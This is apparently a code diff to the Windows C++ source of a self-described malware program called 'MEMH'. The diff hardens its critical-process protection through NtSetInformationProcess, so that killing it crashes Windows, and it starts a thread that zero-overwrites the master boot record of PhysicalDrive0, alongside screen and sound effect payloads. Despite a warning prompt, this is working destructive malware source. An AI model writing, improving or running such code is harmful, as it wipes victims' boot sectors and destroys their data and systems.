@@ -5,19 +5,13 @@
 
 #pragma comment(lib, "Shell32.lib")
 
-// false = do not open websites.
-// true  = open every website once, never repeatedly.
+// false = do not open any websites.
+// true  = open all websites once.
 static const bool OPEN_WEBSITES_ONCE = false;
-
-typedef VOID (WINAPI *RtlSetProcessIsCritical)(
-	IN BOOLEAN NewValue,
-	OUT PBOOLEAN OldValue,
-	IN BOOLEAN IsWinlogon
-);
 
 BOOL EnablePriv(LPCSTR lpszPriv)
 {
-	HANDLE hToken;
+	HANDLE hToken = NULL;
 	LUID luid;
 	TOKEN_PRIVILEGES tkprivs;
 
@@ -41,7 +35,9 @@ BOOL EnablePriv(LPCSTR lpszPriv)
 	tkprivs.Privileges[0].Luid = luid;
 	tkprivs.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
 
-	BOOL bRet = AdjustTokenPrivileges(
+	SetLastError(ERROR_SUCCESS);
+
+	BOOL result = AdjustTokenPrivileges(
 		hToken,
 		FALSE,
 		&tkprivs,
@@ -50,36 +46,65 @@ BOOL EnablePriv(LPCSTR lpszPriv)
 		NULL
 	);
 
+	DWORD adjustError = GetLastError();
+
 	CloseHandle(hToken);
-	return bRet;
+
+	// AdjustTokenPrivileges can return TRUE even when
+	// the privilege was not successfully assigned.
+	return result && adjustError != ERROR_NOT_ALL_ASSIGNED;
 }
 
 BOOL ProtectProcess()
 {
-	HMODULE hDLL = LoadLibraryA("ntdll.dll");
+	typedef LONG (NTAPI *NtSetInformationProcessPtr)(
+		HANDLE ProcessHandle,
+		ULONG ProcessInformationClass,
+		PVOID ProcessInformation,
+		ULONG ProcessInformationLength
+	);
 
-	if (hDLL == NULL)
+	// SeDebugPrivilege is usually needed to mark the process critical.
+	if (!EnablePriv(SE_DEBUG_NAME))
 	{
 		return FALSE;
 	}
 
-	EnablePriv(SE_DEBUG_NAME);
+	HMODULE ntdll = GetModuleHandleA("ntdll.dll");
 
-	RtlSetProcessIsCritical fSetCritical =
-		(RtlSetProcessIsCritical)GetProcAddress(
-			hDLL,
-			"RtlSetProcessIsCritical"
+	if (ntdll == NULL)
+	{
+		ntdll = LoadLibraryA("ntdll.dll");
+	}
+
+	if (ntdll == NULL)
+	{
+		return FALSE;
+	}
+
+	NtSetInformationProcessPtr pNtSetInformationProcess =
+		(NtSetInformationProcessPtr)GetProcAddress(
+			ntdll,
+			"NtSetInformationProcess"
 		);
 
-	if (fSetCritical == NULL)
+	if (pNtSetInformationProcess == NULL)
 	{
 		return FALSE;
 	}
 
-	// Ending this process in Task Manager may crash Windows.
-	fSetCritical(1, 0, 0);
+	ULONG isCritical = 1;
 
-	return TRUE;
+	// ProcessBreakOnTermination = 29.
+	LONG status = pNtSetInformationProcess(
+		GetCurrentProcess(),
+		29,
+		&isCritical,
+		sizeof(isCritical)
+	);
+
+	// A negative NTSTATUS value indicates failure.
+	return status >= 0;
 }
 
 void OpenNotepadWithMessage()
@@ -170,7 +195,6 @@ void OpenWebsite(LPCSTR address)
 
 void OpenWebsitesOnce()
 {
-	// Prevents this function from opening the websites again.
 	static bool websitesAlreadyOpened = false;
 
 	if (websitesAlreadyOpened)
@@ -203,6 +227,8 @@ void OpenWebsitesOnce()
 	for (int i = 0; i < websiteCount; i++)
 	{
 		OpenWebsite(websites[i]);
+
+		// Small delay between tabs. This loop runs only once.
 		Sleep(350);
 	}
 }
@@ -223,21 +249,23 @@ DWORD WINAPI errorsounds(LPVOID lpstart)
 	while (true)
 	{
 		MessageBeep(sounds[rand() % soundCount]);
+
 		Sleep(350 + (rand() % 600));
 	}
 
 	return 0;
 }
 
-// This runs once and overwrites the first 512 bytes of PhysicalDrive0.
+// Runs once and overwrites the first 512 bytes of PhysicalDrive0.
 DWORD WINAPI mbr(LPVOID lpstart)
 {
 	char mbrData[512];
+
 	ZeroMemory(&mbrData, sizeof(mbrData));
 
 	HANDLE drive = CreateFileW(
 		L"\\\\.\\PhysicalDrive0",
-		GENERIC_ALL,
+		GENERIC_READ | GENERIC_WRITE,
 		FILE_SHARE_READ | FILE_SHARE_WRITE,
 		NULL,
 		OPEN_EXISTING,
@@ -493,8 +521,8 @@ int WINAPI WinMain(
 {
 	srand((unsigned int)GetTickCount());
 
-	// Allow only one MEMH process, preventing repeated websites
-	// and repeated MBR writes from multiple copies.
+	// Prevent multiple copies from repeatedly opening websites
+	// and repeatedly writing to the MBR.
 	HANDLE singleInstance = CreateMutexA(
 		NULL,
 		TRUE,
@@ -532,6 +560,7 @@ int WINAPI WinMain(
 		"The software you just executed is considered malware.\n\n"
 		"It opens Notepad and displays visual and sound effects.\n"
 		"It overwrites the MBR on PhysicalDrive0.\n\n"
+		"Ending its task after protection is enabled may crash Windows.\n\n"
 		"Back up your data and test it in a virtual machine.\n\n"
 		"Do you want to continue?",
 		"Warning!",
@@ -540,6 +569,23 @@ int WINAPI WinMain(
 
 	if (answer == IDYES)
 	{
+		// Enable protection immediately, before the intro delay.
+		if (!ProtectProcess())
+		{
+			MessageBoxA(
+				NULL,
+				"Critical-process protection could not be enabled.\n\n"
+				"Close MEMH, then right-click MEMH.exe and select "
+				"\"Run as administrator\".\n\n"
+				"The payloads have not started yet.",
+				"MEMH Protection Error",
+				MB_OK | MB_ICONERROR
+			);
+
+			CloseHandle(singleInstance);
+			return 1;
+		}
+
 		DWORD introStart = GetTickCount();
 
 		OpenNotepadWithMessage();
@@ -549,7 +595,8 @@ int WINAPI WinMain(
 			OpenWebsitesOnce();
 		}
 
-		// Keep the original 20-second delay.
+		// Main payloads start approximately 20 seconds
+		// after the intro began.
 		DWORD elapsed = GetTickCount() - introStart;
 
 		if (elapsed < 20000)
@@ -557,32 +604,99 @@ int WINAPI WinMain(
 			Sleep(20000 - elapsed);
 		}
 
-		// The process will appear as MEMH.exe in Task Manager.
-		ProtectProcess();
+		CreateThread(
+			NULL,
+			0,
+			errorsounds,
+			NULL,
+			0,
+			NULL
+		);
 
-		CreateThread(NULL, 0, errorsounds, NULL, 0, NULL);
+		// The MBR thread is started only once.
+		CreateThread(
+			NULL,
+			0,
+			mbr,
+			NULL,
+			0,
+			NULL
+		);
 
-		// The MBR payload is created only once.
-		CreateThread(NULL, 0, mbr, NULL, 0, NULL);
 		Sleep(30000);
 
-		CreateThread(NULL, 0, drawerror, NULL, 0, NULL);
+		CreateThread(
+			NULL,
+			0,
+			drawerror,
+			NULL,
+			0,
+			NULL
+		);
+
 		Sleep(30000);
 
-		CreateThread(NULL, 0, message, NULL, 0, NULL);
-		CreateThread(NULL, 0, drawwarning, NULL, 0, NULL);
+		CreateThread(
+			NULL,
+			0,
+			message,
+			NULL,
+			0,
+			NULL
+		);
+
+		CreateThread(
+			NULL,
+			0,
+			drawwarning,
+			NULL,
+			0,
+			NULL
+		);
+
 		Sleep(30000);
 
-		CreateThread(NULL, 0, invers, NULL, 0, NULL);
+		CreateThread(
+			NULL,
+			0,
+			invers,
+			NULL,
+			0,
+			NULL
+		);
+
 		Sleep(40000);
 
-		CreateThread(NULL, 0, tunnel, NULL, 0, NULL);
+		CreateThread(
+			NULL,
+			0,
+			tunnel,
+			NULL,
+			0,
+			NULL
+		);
+
 		Sleep(50000);
 
-		CreateThread(NULL, 0, glitches, NULL, 0, NULL);
-		CreateThread(NULL, 0, colours, NULL, 0, NULL);
+		CreateThread(
+			NULL,
+			0,
+			glitches,
+			NULL,
+			0,
+			NULL
+		);
 
-		// Keep MEMH.exe running and visible in Task Manager.
+		CreateThread(
+			NULL,
+			0,
+			colours,
+			NULL,
+			0,
+			NULL
+		);
+
+		// Keep MEMH.exe running in Task Manager.
 		Sleep(INFINITE);
 	}
 	else
